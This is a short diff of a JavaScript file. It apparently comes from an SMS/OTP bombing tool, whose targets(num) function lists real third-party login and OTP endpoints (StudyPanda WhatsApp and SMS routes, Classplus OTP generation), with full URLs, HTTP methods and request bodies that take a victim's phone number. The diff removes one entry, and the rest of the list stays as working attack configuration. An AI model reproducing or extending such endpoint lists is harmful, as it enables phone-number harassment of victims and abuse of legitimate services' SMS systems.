@@ -37,8 +37,7 @@ function targets(num) {
     a("StudyPanda WA Old","WhatsApp","https://studypanda.live/api/nt-auth","POST",F,J({action:"check_user",mobile:n,device_id:"jituxpanda_access_84b6e11126404350b2943e69d91b1427mx0c2pi0",is_sms:"2"})),
     a("StudyPanda SciFun","SMS",`https://studypanda.live/api/scienceandfun/login?phone=${n}`,"GET",{}),
     a("StudyPanda Vibrant","SMS",`https://studypanda.live/api/vibrant/login?phone=${n}`,"GET",{}),
-    a("Classplus","SMS","https://api.classplusapp.com/cams/uploader/otp/generate","POST",F,J({mobile:n,countryCode:"91",orgCode:"classplus"}))
-  ];
+    ];
 }
 
 function splitUrl(fullUrl) {
